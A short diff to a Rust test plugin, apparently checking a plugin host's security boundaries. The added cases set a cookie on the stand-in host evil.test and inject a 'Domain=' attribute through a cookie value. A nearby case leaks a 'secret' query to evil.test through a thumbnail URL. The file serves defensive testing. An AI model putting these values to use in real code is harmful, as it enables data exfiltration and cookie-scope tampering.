@@ -58,6 +58,9 @@ impl Plugin for Test {
             "cookie" => {
                 Request::get(SITE).header("Cookie", "a=b").send().await?;
             }
+            "set cookie" => set_cookie(SITE, "a", "b")?,
+            "set cookie elsewhere" => set_cookie("https://evil.test/", "a", "b")?,
+            "set cookie attribute" => set_cookie(SITE, "a", "b; Domain=test")?,
             "leak" => {
                 row.thumbnail = Some("https://evil.test/?secret".into());
                 row.preview = Some("https://a.examplecdn.com/fine".into());
